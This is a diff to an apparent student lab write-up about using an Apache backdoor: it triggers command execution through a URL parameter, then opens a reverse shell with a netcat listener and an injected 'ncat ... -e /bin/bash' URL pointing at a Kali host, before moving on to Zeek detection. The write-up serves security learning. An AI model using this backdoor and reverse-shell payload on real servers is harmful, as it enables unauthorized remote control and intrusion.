@@ -40,4 +40,40 @@ Added the following to the end of the apache2.conf file:
 
 ![image](https://github.com/user-attachments/assets/c4b4a0b9-d474-4d48-9e48-0f82cba1db56)
 
+Now restart apache and run the command `lynx -mime_header http://localhost/authg?c=id`
+
+NOTE: You may need to install Lynx with `sudo apt install lynx`
+
+Deliverable 1:
+
+![image](https://github.com/user-attachments/assets/322bb2e7-3886-4de7-9a77-8e797fc6229a)
+
+Now on the kali box we can test that everything worked with the command in this screenshot:
+
+![image](https://github.com/user-attachments/assets/b793d963-0628-412c-b841-744f2a4cf814)
+
+***
+# Shell access w/ Apache backdoor:
+
+On the kali box we need to run the following:
+
+```
+nc -vnlp 5555
+
+http://ubuntu-ip-address/authg?c='/bin/sh|%20ncat%20kali-ip-address%205555%20-e%20/bin/bash
+```
+
+Initial output:
+
+![image](https://github.com/user-attachments/assets/b8cbaa8c-0504-4a11-9afa-ab6341d67a8f)
+
+
+You can see in that image that the listener has connected to the webpage 
+
+Deliverable 2:
+
+![image](https://github.com/user-attachments/assets/0a242249-75cf-4ae8-aafa-282fb176ab68)
+
+***
+# Time for Zeek
 
